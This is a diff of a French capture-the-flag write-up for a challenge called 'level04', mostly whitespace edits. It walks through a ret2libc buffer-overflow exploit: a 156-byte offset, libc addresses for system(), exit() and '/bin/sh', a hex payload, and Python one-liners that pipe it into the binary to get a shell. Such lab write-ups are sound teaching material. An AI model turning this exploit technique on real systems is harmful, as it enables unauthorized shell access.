@@ -21,7 +21,7 @@ int main(void) {
             wait(&wait_status);
             syscall_number = ptrace(PTRACE_PEEKUSER, child_pid, 0x2c, 0);
         } while (syscall_number != 11);
-        
+
         kill(child_pid, SIGKILL);  // Block execve!
     }
     return 0;
@@ -38,6 +38,7 @@ int main(void) {
 Plutôt que d'exécuter du shellcode, on appelle `system("/bin/sh")` via la libc.
 
 **Payload** :
+
 ```
 [buffer overflow] + [return address = system()] + [exit()] + ["/bin/sh" pointer]
 ```
@@ -47,6 +48,7 @@ Plutôt que d'exécuter du shellcode, on appelle `system("/bin/sh")` via la libc
 ## Étape 1 : Trouver l'offset
 
 Utiliser **cyclic pattern** (Image 2) :
+
 - Pattern : `AaA0Aa1Aa2Aa3A...` (200 bytes)
 - Register qui crash : `0x41326641`
 - Offset trouvé : **156 bytes**
@@ -75,6 +77,7 @@ env -i PWD=$PWD gdb /home/users/level04/level04
 ```
 
 **Addresses trouvées** :
+
 - `system()` : `0xf7e6aed0`
 - `exit()` : `0xf7e5eb70`
 - `"/bin/sh"` : `0xf7f897ec`
@@ -90,11 +93,13 @@ Stack ROP (little-endian x86) :
 ```
 
 En hex (little-endian) :
+
 ```
 A * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"
 ```
 
 Logique :
+
 1. Overflow 156 bytes → overwrite RIP
 2. RIP = `system()` → exécute system
 3. Arg1 (via stack) = `"/bin/sh"` pointer
@@ -103,14 +108,6 @@ Logique :
 ---
 
 ## Étape 4 : Exploitation
-
-```bash
-env -i PWD=$PWD /home/users/level04/level04 << EOF
-$(python -c 'print "A" * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"')
-EOF
-```
-
-Ou en one-liner :
 
 ```bash
 (python -c 'print "A" * 156 + "\xd0\xae\xe6\xf7" + "\x70\xeb\xe5\xf7" + "\xec\x97\xf8\xf7"'; cat) | ./level04
